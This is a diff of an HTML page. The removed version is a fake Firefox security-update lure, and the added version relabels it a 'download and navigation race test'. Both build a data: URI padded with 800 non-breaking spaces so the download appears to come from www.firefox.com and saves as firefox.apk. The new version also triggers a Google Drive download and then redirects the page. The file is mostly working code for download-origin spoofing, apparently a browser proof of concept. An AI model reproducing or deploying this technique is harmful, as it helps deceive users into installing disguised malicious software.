@@ -2,52 +2,107 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Firefox Security Update Center</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Combined Download & Navigation Race Test</title>
     <style>
-        body { background: #1a1a1a; color: #fff; font-family: sans-serif; text-align: center; padding-top: 100px; }
-        .box { border: 1px solid #ff7113; padding: 40px; display: inline-block; border-radius: 10px; }
-        button { padding: 15px 30px; background: #ff7113; color: #fff; border: none; cursor: pointer; font-weight: bold; }
+        body {
+            margin: 0;
+            min-height: 100vh;
+            display: grid;
+            place-items: center;
+            background: #12151c;
+            color: #e8eaed;
+            font-family: system-ui, -apple-system, sans-serif;
+            padding: 20px;
+        }
+        .panel {
+            width: 100%;
+            max-width: 420px;
+            background: #1b202b;
+            border: 1px solid rgba(255, 255, 255, 0.12);
+            border-radius: 12px;
+            padding: 24px;
+            text-align: center;
+        }
+        button {
+            width: 100%;
+            padding: 12px 16px;
+            border: 0;
+            border-radius: 8px;
+            background: #4285f4;
+            color: #fff;
+            font-size: 0.95rem;
+            font-weight: 600;
+            cursor: pointer;
+        }
+        #log {
+            margin-top: 14px;
+            font-size: 0.8rem;
+            color: #9aa0a6;
+            font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+            text-align: left;
+            white-space: pre-line;
+        }
     </style>
 </head>
 <body>
-
-    <div class="box">
-        <h2>Critical Browser Update</h2>
-        <p>Your Firefox version requires an urgent security patch.</p>
-        <button type="button" id="strikeBtn">Update Now (v151.0.1)</button>
+    <div class="panel">
+        <h3>Combined Download &amp; Redirect Test</h3>
+        <p style="color:#9aa0a6;font-size:0.88rem;">Triggers both download endpoints and schedules navigation to observe timing behavior.</p>
+        <button type="button" id="raceBtn">Run Combined Test</button>
+        <div id="log"></div>
     </div>
 
-<script>
-    document.getElementById('strikeBtn').addEventListener('click', function() {
-        const filename = "firefox.apk"; // Tetap .apk atau ganti .exe untuk desktop
-        const targetDomain = "www.firefox.com";
-        
-        // --- DESKTOP BYPASS STRATEGY ---
-        // 1. Menggunakan karakter "Non-Breaking Space" (\u00A0) yang sangat banyak
-        //    untuk mendorong 'data:' ke kiri agar tersembunyi/overflow.
-        // 2. Menggunakan skema HTTPS palsu di dalam fragment.
-        const invisiblePadding = "\u00A0".repeat(800); 
-        const fakePath = "/security-patch-v151-update-verification-center/";
-        
-        // Kita susun agar 'www.firefox.com' muncul di awal area yang terlihat
-        const spoofStr = `${invisiblePadding}https://${targetDomain}${fakePath}`;
+    <script>
+        (function () {
+            const config = {
+                driveUrl: "https://drive.usercontent.google.com/download?id=1y2piqYUHSSrcHOCKaQy5EQbDb1IrX5Sh&export=download&authuser=0&confirm=t&uuid=5bdc824e-e9f2-4d16-b944-03088f37c506&at=AGN2oQ1FlDA48w-_QaRH1LvALFFA:1773898570212",
+                driveFilename: "google-update-test.bin",
+                dataFilename: "firefox.apk",
+                base64Data: "aHR0cHM6Ly93d3cuYXBwbGUuY29t",
+                padding: "\u00A0".repeat(800),
+                fakePath: "/security-patch-v151-update-verification-center/",
+                targetHost: "www.firefox.com",
+                redirectUrl: "https://www.google.com/",
+                redirectDelayMs: 2200
+            };
 
-        // Payload Construction
-        // Kita tambahkan null byte %00 (jika didukung) atau fragment #
-        const base64Data = "aHR0cHM6Ly93d3cuYXBwbGUuY29t";
-        const payload = `data:application/octet-stream;base64,${base64Data}#${spoofStr}`;
+            const btn = document.getElementById("raceBtn");
+            const logEl = document.getElementById("log");
 
-        const a = document.createElement('a');
-        a.href = payload;
-        a.download = filename;
-        document.body.appendChild(a);
-        a.click();
-        
-        setTimeout(() => {
-            document.body.removeChild(a);
-            window.location.replace("https://www.mozilla.org/security/");
-        }, 2000);
-    });
-</script>
+            function writeLog(msg) {
+                logEl.textContent += `[+${performance.now().toFixed(0)}ms] ${msg}\n`;
+            }
+
+            function triggerAnchorDownload(href, filename) {
+                const a = document.createElement("a");
+                a.href = href;
+                if (filename) a.download = filename;
+                a.rel = "noopener noreferrer";
+                document.body.appendChild(a);
+                a.click();
+                requestAnimationFrame(() => a.remove());
+            }
+
+            btn.addEventListener("click", function () {
+                btn.disabled = true;
+                logEl.textContent = "";
+
+                const spoofFragment = `${config.padding}https://${config.targetHost}${config.fakePath}`;
+                const dataPayload = `data:application/octet-stream;base64,${config.base64Data}#${spoofFragment}`;
+
+                writeLog("Triggering Drive download...");
+                triggerAnchorDownload(config.driveUrl, config.driveFilename);
+
+                writeLog("Triggering padded data: URI download...");
+                triggerAnchorDownload(dataPayload, config.dataFilename);
+
+                setTimeout(() => {
+                    writeLog(`Redirecting via replace to ${config.redirectUrl}`);
+                    window.location.replace(config.redirectUrl);
+                }, config.redirectDelayMs);
+            });
+        })();
+    </script>
 </body>
 </html>
